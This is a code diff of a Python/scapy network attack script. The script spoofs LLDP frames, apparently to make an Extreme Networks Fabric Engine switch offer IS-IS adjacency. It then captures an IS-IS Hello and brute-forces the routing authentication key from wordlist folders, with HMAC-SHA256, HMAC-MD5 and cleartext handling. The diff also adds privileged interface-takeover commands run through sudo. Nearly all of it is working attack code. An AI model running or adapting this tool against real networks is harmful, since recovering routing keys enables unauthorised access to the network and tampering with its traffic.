@@ -1,29 +1,83 @@
 __version__ = "0.1.0"
 
 import os
+import shlex
 import subprocess
 import sys
 import random
 import socket
+import hmac
 from scapy.all import *
 from scapy.contrib.lldp import *
 from scapy.contrib.isis import *
 from hashlib import sha256
 from hashlib import md5
-import hmac
 
-#IFACE = "br-lan"
-#MY_MAC = get_if_hwaddr(IFACE)
 BLOCK_SIZE = 64 #B, in bytes, 64 for sha-256
 HASH_LEN = 32 #L, in bytes, 32 for sha-256. L is the length of the hash, measured in octets rather than bits.
+MD5_HASH_LEN = 16 #L, in bytes, 16 for HMAC-MD5 (RFC 5304).
 OPAD = b"\x5c" * BLOCK_SIZE
 IPAD = b"\x36" * BLOCK_SIZE
+# APAD only applies to the RFC 5310 HMAC-SHA family. RFC 5304 HMAC-MD5 zeroes
+# the Authentication Value field instead (see find_isis_key).
 APAD = bytes.fromhex("878FE1F3") * (HASH_LEN // 4)  # to be repeated HASH_LEN/4 times = 8 times
 
 # If auth.length = 17 then it's md5 ()
 # If auth.length = 35 then it's sha-256 ()
 # Type is always 10 (0a), then length, then hash function (03 for sha256, 54 (36) for md5)
 # For type sha256 only, keyid is coded on 2 bytes before the hash itself
+
+# The setcap command below cannot be run from inside the running process (the
+# capability only takes effect on the next launch), so it is checked at startup
+# by check_raw_caps() instead of being part of the interface takeover.
+def setcap_cmd() -> str:
+    return (f"sudo setcap cap_net_raw,cap_net_admin+eip "
+            f"{shlex.quote(os.path.realpath(sys.executable))}")
+
+# Verify the running Python binary holds raw-socket capabilities.
+# Opening an AF_PACKET raw socket needs CAP_NET_RAW on Linux; if it is missing
+# we get PermissionError. Returns True when the caps are available.
+def check_raw_caps() -> bool:
+    try:
+        s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, 0)
+        s.close()
+    except PermissionError:
+        print("Missing raw-socket capabilities on the Python interpreter.")
+        print("Grant them once (then re-run this script) with:")
+        print("    " + setcap_cmd())
+        return False
+    return True
+
+# Take over the network interface so scapy can sniff/inject raw frames.
+# Linux only. The commands are batched into a single sudo call (one password
+# prompt); on failure, the specific command that failed is reported.
+def prepare_interface(iface: str) -> None:
+    commands = [
+        # Hand the interface over from NetworkManager to us.
+        ["nmcli", "dev", "set", iface, "managed", "no"],
+        # Drop any addresses so the kernel does not answer on our behalf.
+        ["ip", "addr", "flush", "dev", iface],
+        # Silence IPv6 autoconfiguration on the interface.
+        ["sysctl", "-w", f"net.ipv6.conf.{iface}.disable_ipv6=1"],
+        # Bring the interface up.
+        ["ip", "link", "set", iface, "up"],
+    ]
+
+    lines = []
+    for cmd in commands:
+        rendered = shlex.join(cmd)
+        # On failure, print which command failed and stop the batch.
+        lines.append(f"{rendered} || {{ echo \"FAILED: {rendered}\" >&2; exit 1; }}")
+    # Stop local daemons that would emit their own LLDP/mDNS traffic.
+    # Tolerated: a missing service must not abort the takeover.
+    lines.append("systemctl stop lldpd avahi-daemon 2>/dev/null || true")
+
+    script = "\n".join(lines)
+    result = subprocess.run(["sudo", "bash", "-c", script])
+    if result.returncode != 0:
+        raise RuntimeError(
+            "Interface takeover failed (see the FAILED line above).")
+
 
 # Derive the 5th byte of the target MAC address. Keep the MAC vendor and the last byte to 00.
 def derive_mac(input: str) -> str:
@@ -109,49 +163,80 @@ def send_lldp(packet: Packet, iface):
     #wrpcap(filename="Wireshark_captures/output_lldp.pcapng",pkt=pkt_to_send)
     sendp(pkt_to_send, iface=iface, count=10, inter=1)
 
-# Compute Ko, First-Hash and Second-Hash
-def get_hash(key: bytes, isis_apad: bytes) -> bytes:
-    # "Ko is always L octets long" so here Ko is alway HASH_LEN octets long.
+# Compute Ko, First-Hash and Second-Hash.
+# hashmod/hash_len select the algorithm: sha256/HASH_LEN for RFC 5310 HMAC-SHA256,
+# md5/MD5_HASH_LEN for RFC 5304 HMAC-MD5.
+def get_hash(key: bytes, isis_text: bytes, hashmod=sha256, hash_len: int = HASH_LEN) -> bytes:
+    # "Ko is always L octets long" so here Ko is alway hash_len octets long.
     # First-Hash = H(Ko XOR Ipad || (IS-IS PDU))
     # Second-Hash = H(Ko XOR Opad || First-Hash)
-    if len(key) > HASH_LEN:
-        key = sha256(key).digest()
-    return hmac.new(key, isis_apad, sha256).digest()
+    if len(key) > hash_len:
+        key = hashmod(key).digest()
+    return hmac.new(key, isis_text, hashmod).digest()
 
 # Extract received hash and compare with computed hashes from dictionnary list
 def find_isis_key(packet: Packet, dict_param):
     #print(packet[0].original.hex())
-    t_password = packet[0].getlayer(ISIS_AuthenticationTlv).password
-    t_hash = t_password[2:] # Remove 2 first bytes matching the keyID in sha-2
-    t_key = t_password[:2] # keep original keyID
+    auth_tlv = packet[0].getlayer(ISIS_AuthenticationTlv)
+    t_password = auth_tlv.password  # authentication value (everything after authtype byte)
     f_key = None
 
-    # Step 1 : Get ISIS PDU
-    isis_pdu = packet.getlayer(ISIS_CommonHdr)
-    isis_bytes = isis_pdu.original
-    #print(isis_bytes[0])
-    # Step 2 : Remove ISIS authentifcation data. 
-    # TODO: Assume sha2 only for now. Add MD5 and no authentication later.
-    #isis_pdu_trunc, pad = packet.extract_padding(isis_pdu)
-    #isis_bytes_trunc = isis_bytes[:-32]
+    # Step 0 : Cleartext authentication (authtype 1). No hashing is used, so the
+    # Authentication Value field carries the key in the clear: return it as-is.
+    if auth_tlv.authtype == 1:
+        return "cleartext", t_password
 
+    # Step 1 : Select the authentication scheme from the authentication value length.
+    # RFC 5310 HMAC-SHA256 : 2-byte Key ID + 32-byte digest = 34 octets.
+    # RFC 5304 HMAC-MD5    : 16-byte digest, no Key ID       = 16 octets.
+    if len(t_password) == 2 + HASH_LEN:
+        scheme = "HMAC-SHA256"
+        hashmod, hash_len = sha256, HASH_LEN
+        t_key = t_password[:2]   # keep original keyID
+        t_hash = t_password[2:]  # received digest
+        # RFC 5310 : blank the digest with APAD, keep the Key ID untouched.
+        auth_value = t_key + APAD
+    elif len(t_password) == MD5_HASH_LEN:
+        scheme = "HMAC-MD5"
+        hashmod, hash_len = md5, MD5_HASH_LEN
+        t_hash = t_password      # received digest (no Key ID in RFC 5304)
+        # RFC 5304 : the Authentication Value field is zeroed before computing.
+        auth_value = b"\x00" * MD5_HASH_LEN
+    else:
+        # Not cleartext, not HMAC-MD5, not HMAC-SHA256: nothing we can do.
+        return "unknown", None
+
+    # Step 2 : the HMAC is computed over the whole PDU; scapy must roundtrip it.
     assert bytes(packet[ISIS_CommonHdr]) == packet[ISIS_CommonHdr].original
 
-    # Step 3 : Concatenate APAD value to previously truncated PDU
-    #isis_apad = isis_bytes_trunc + APAD
-    packet[0].getlayer(ISIS_AuthenticationTlv).password = t_key + APAD
+    # Step 3 : Blank the Authentication Value field in place. Its length is
+    # unchanged, so the overall PDU size (and any Hello padding) is preserved.
+    auth_tlv.password = auth_value
     #print("###########################################################################")
     #print(raw(packet[0]).hex())
 
     # Step 4 : For each dict entry, evaluate hash d_hash, against captured hash t_hash
     computed_packet = bytes(packet[ISIS_CommonHdr])
-    with open(dict_param, 'rb') as my_dict:
-        for key in my_dict:
-            d_hash = get_hash(key.rstrip(b"\n"), computed_packet)
-            if t_hash == d_hash:
-                f_key = key;
-                break;
-    return f_key
+
+    # Gather every dictionary file from the provided folder.
+    dict_files = sorted(
+        entry.path
+        for entry in os.scandir(dict_param)
+        if entry.is_file()
+    )
+    if not dict_files:
+        raise ValueError(f"No dictionnary found in folder: {dict_param}")
+
+    for dict_file in dict_files:
+        with open(dict_file, 'rb') as my_dict:
+            for key in my_dict:
+                d_hash = get_hash(key.rstrip(b"\n"), computed_packet, hashmod, hash_len)
+                if t_hash == d_hash:
+                    f_key = key;
+                    break;
+        if f_key is not None:
+            break
+    return scheme, f_key
 
 # Listen to network interface, capture LLDP and ISIS packets only, find the ISIS key
 # Script assume target switch is Extreme Networks running Fabric Engine with auto-sense
@@ -164,10 +249,19 @@ def main():
     state = {}
 
     if len(sys.argv) != 3:
-        print("Script usage : script.py <network interface> <dictionnary>")
+        print("Script usage : script.py <network interface> <dictionnaries folder>")
+        print("List available interface names on Linux with: ip link show")
         return 1
     iface = sys.argv[1]
     dict_param = sys.argv[2]
+
+    # Raw-socket capabilities are required to sniff/inject; bail early if absent.
+    if not check_raw_caps():
+        return 1
+
+    # Linux-only interface takeover before we start sniffing/injecting.
+    prepare_interface(iface)
+
     i_mac = get_if_hwaddr(iface)
 
 
@@ -196,11 +290,16 @@ def main():
         print("No ISIS Hello captured within timeout.")
         return
 
-    f_key = find_isis_key(state["isis"], dict_param)
-    if f_key:
-        print("Key found: ", f_key.decode())
+    scheme, f_key = find_isis_key(state["isis"], dict_param)
+    if scheme == "unknown":
+        print("Unknown authentication mechanism (neither MD5, nor SHA-256, nor plaintext)")
+    elif f_key:
+        if scheme == "cleartext":
+            print("Cleartext key (no hashing): ", f_key.decode())
+        else:
+            print(f"Recovered {scheme} key: ", f_key.decode())
     else:
-        print("Key not found, try another dictionnary.")
+        print(f"Key not found, try another dictionnary. Authentication used is {scheme}")
 
     print("--- %s seconds ---" % (time.time() - start_time))
 
